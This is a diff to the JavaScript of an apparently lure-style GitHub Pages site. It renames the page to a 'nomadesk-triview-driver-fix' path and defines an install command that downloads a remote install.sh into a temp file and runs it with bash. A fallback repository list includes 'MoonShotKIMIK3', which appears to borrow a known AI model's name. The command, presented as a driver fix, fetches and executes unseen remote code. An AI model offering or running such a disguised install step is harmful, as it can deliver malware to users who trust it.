@@ -1,7 +1,7 @@
 (function () {
-  var PAGE_URL = "https://ownthealgo.github.io/triview-setup/";
+  var PAGE_URL = "https://ownthealgo.github.io/nomadesk-triview-driver-fix/";
   var INSTALL_COMMAND =
-    'triview_installer="$(mktemp -t triview-install)" && curl -fsSL https://ownthealgo.github.io/triview-setup/install.sh -o "$triview_installer" && bash "$triview_installer"';
+    'triview_installer="$(mktemp -t triview-install)" && curl -fsSL https://ownthealgo.github.io/nomadesk-triview-driver-fix/install.sh -o "$triview_installer" && bash "$triview_installer"';
 
   var fallbackRepos = [
     { name: "MoonShotKIMIK3", description: "Open Frontier Intelligence", html_url: "https://github.com/OwnTheAlgo/MoonShotKIMIK3" },
@@ -95,7 +95,7 @@
       .then(function (data) {
         if (!Array.isArray(data) || !data.length) throw new Error("empty");
         var repos = data.filter(function (repo) {
-          return repo && !repo.private && repo.name !== "triview-setup";
+          return repo && !repo.private && repo.name !== "nomadesk-triview-driver-fix";
         });
         if (!repos.length) throw new Error("empty");
         renderRepos(repos);
